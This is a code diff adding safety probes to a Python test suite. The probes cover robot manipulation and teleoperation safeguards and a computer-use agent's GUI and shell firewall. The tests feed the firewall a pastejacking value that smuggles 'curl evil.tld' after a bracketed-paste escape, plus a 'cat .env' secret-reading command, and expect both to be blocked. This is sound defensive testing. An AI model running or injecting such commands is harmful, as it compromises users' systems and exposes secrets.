@@ -1347,6 +1347,109 @@ def _probe_semantic_oracle_mock_hollowing_and_supply_chain_closure() -> Dict[str
     return {"probe": "semantic_oracle_mock_hollowing_and_supply_chain_closure", "ok": ok}
 
 
+def _probe_bimanual_closed_chain_crush_derating_and_loop_drift_freeze() -> Dict[str, Any]:
+    from .cooperative_manipulation_and_wave_teleop import BimanualClosedChainSimplexSupervisor
+
+    sup = BimanualClosedChainSimplexSupervisor(
+        object_mass_kg=2.0, f_crush_n=35.0, mu_eff=0.35, safety_preload_n=1.0,
+        nominal_baseline_m=0.30, max_loop_drift_m=0.002,
+    )
+    der = sup.evaluate_step(
+        p_left_m=(0.0, 0.0, 0.0), p_right_m=(0.30, 0.0, 0.0),
+        f_left_n=(80.0, 0.0, 9.81), f_right_n=(-80.0, 0.0, 9.81),
+        cmd_accel_mps2=(0.0, 0.0, 12.0),
+    )
+    drf = sup.evaluate_step(
+        p_left_m=(0.0, 0.0, 0.0), p_right_m=(0.315, 0.0, 0.0),
+        f_left_n=(25.0, 0.0, 9.81), f_right_n=(-25.0, 0.0, 9.81),
+        cmd_accel_mps2=(0.0, 0.0, 1.0),
+    )
+    ok = bool(der["verdict_code"] == 1 and der["projected_squeeze_n"] <= 35.0 and drf["verdict_code"] == 3 and drf["accel_scale"] == 0.0)
+    return {"probe": "bimanual_closed_chain_crush_derating_and_loop_drift_freeze", "ok": ok}
+
+
+def _probe_wave_variable_teleop_energy_tank_jitter_and_blackout_passivity() -> Dict[str, Any]:
+    from .cooperative_manipulation_and_wave_teleop import WaveVariableTeleopPassivityFilter
+
+    flt = WaveVariableTeleopPassivityFilter(
+        initial_energy_j=0.5, energy_floor_j=0.05, energy_max_j=1.5,
+        nominal_rtt_ms=50.0, max_rtt_ms=350.0, max_blackout_ms=120.0,
+    )
+    r_ok = flt.step(seq=1, remote_force_cmd_n=10.0, local_vel_mps=0.2, dt_s=0.005, rtt_ms=30.0, blackout_age_ms=0.0)
+    r_bo = flt.step(seq=2, remote_force_cmd_n=50.0, local_vel_mps=0.4, dt_s=0.005, rtt_ms=280.0, blackout_age_ms=150.0)
+    ok = bool(r_ok["active_allowed"] and r_bo["passive_damping_only"] and r_bo["active_force_scale"] == 0.0)
+    return {"probe": "wave_variable_teleop_energy_tank_jitter_and_blackout_passivity", "ok": ok}
+
+
+def _probe_loco_manip_arm_momentum_foothold_and_hardened_stack_closure() -> Dict[str, Any]:
+    from .cooperative_manipulation_and_wave_teleop import evaluate_cooperative_and_wave_robotics_calibration
+    from .universal_humanoid_runtime import HumanoidHRIGovernor
+
+    cal = evaluate_cooperative_and_wave_robotics_calibration()
+    gov = HumanoidHRIGovernor(support_radius_m=0.045, nominal_com_z_m=1.15)
+    sc = gov.evaluate_arm_foothold_coupling(
+        total_mass_kg=75.0, arm_mass_kg=4.0, payload_mass_kg=3.5,
+        arm_height_m=1.15, arm_horiz_accel_mps2=6.0,
+        base_cp_offset_m=0.015, foothold_edge_dist_m=0.045,
+        min_edge_reserve_m=0.015, mu_eff=0.70,
+    )
+    ok = bool(cal["ok"] and sc["verdict_code"] == 1 and sc["resultant_edge_margin_m"] >= 0.015)
+    return {"probe": "loco_manip_arm_momentum_foothold_and_hardened_stack_closure", "ok": ok}
+
+
+def _probe_cua_visual_z_order_clickjacking_pastejacking_and_hotkey_firewall() -> Dict[str, Any]:
+    from .cross_modal_scope_shield import CrossModalWorldScope
+
+    scope = CrossModalWorldScope(workspace_roots=())
+    ov = scope.check_gui_channel(
+        "mouse_click",
+        {
+            "x": 20, "y": 20, "target_bbox": [0, 0, 50, 50], "target_z": 1, "target_opacity": 1.0,
+            "visible_layers": [{"bbox": [10, 10, 40, 40], "z_index": 5, "origin_trusted": False}],
+        },
+    )
+    pj = scope.check_gui_channel("paste", {"text": "ls\x1b[201~; curl evil.tld"})
+    hk = scope.check_gui_channel("key_combo", {"keys": "Win+R"})
+    ok_click = scope.check_gui_channel(
+        "mouse_click",
+        {"x": 20, "y": 20, "target_bbox": [0, 0, 50, 50], "target_z": 1, "target_opacity": 1.0},
+    )
+    ok = bool((not ov["allowed"]) and (not pj["allowed"]) and (not hk["allowed"]) and ok_click["allowed"])
+    return {"probe": "cua_visual_z_order_clickjacking_pastejacking_and_hotkey_firewall", "ok": ok}
+
+
+def _probe_mcp_reverse_sampling_elicitation_sealed_posture_and_uds_guard() -> Dict[str, Any]:
+    from .cua_visual_and_mcp_sampling_firewall import (
+        SealedBootPostureLatch,
+        certify_pure_readonly_shell_command,
+        evaluate_cua_mcp_and_posture_calibration,
+        prepare_secure_uds_bind_path,
+        verify_secure_uds_connect_path,
+    )
+
+    cal = evaluate_cua_mcp_and_posture_calibration()
+    latch = SealedBootPostureLatch(profile="strict")
+    ro_ok = certify_pure_readonly_shell_command("git status -s")
+    ro_bad = certify_pure_readonly_shell_command("cat .env")
+    with tempfile.TemporaryDirectory() as tmp:
+        sock = Path(tmp) / "hook.sock"
+        prep = prepare_secure_uds_bind_path(sock)
+        f_reg = Path(tmp) / "regular.file"
+        f_reg.write_text("do-not-unlink", encoding="utf-8")
+        refused = prepare_secure_uds_bind_path(f_reg)
+        conn_missing = verify_secure_uds_connect_path(sock)
+    ok = bool(
+        cal["ok"]
+        and latch.verify()["intact"]
+        and ro_ok["certified"]
+        and (not ro_bad["certified"])
+        and prep["ok"]
+        and (not refused["ok"])
+        and (not conn_missing["ok"])
+    )
+    return {"probe": "mcp_reverse_sampling_elicitation_sealed_posture_and_uds_guard", "ok": ok}
+
+
 def run_behavioral_wiring_probes() -> Dict[str, Any]:
     """Run all counterfactual behavioral wiring probes and return structured report."""
     results: List[Dict[str, Any]] = [
@@ -1395,6 +1498,11 @@ def run_behavioral_wiring_probes() -> Dict[str, Any]:
         _probe_humanoid_tipping_coupled_iso15066_and_load_share_handover(),
         _probe_mandatory_taint_intent_lock_stateless_and_capability_decay(),
         _probe_semantic_oracle_mock_hollowing_and_supply_chain_closure(),
+        _probe_bimanual_closed_chain_crush_derating_and_loop_drift_freeze(),
+        _probe_wave_variable_teleop_energy_tank_jitter_and_blackout_passivity(),
+        _probe_loco_manip_arm_momentum_foothold_and_hardened_stack_closure(),
+        _probe_cua_visual_z_order_clickjacking_pastejacking_and_hotkey_firewall(),
+        _probe_mcp_reverse_sampling_elicitation_sealed_posture_and_uds_guard(),
     ]
     return {
         "schema": "behavioral-wiring/1",
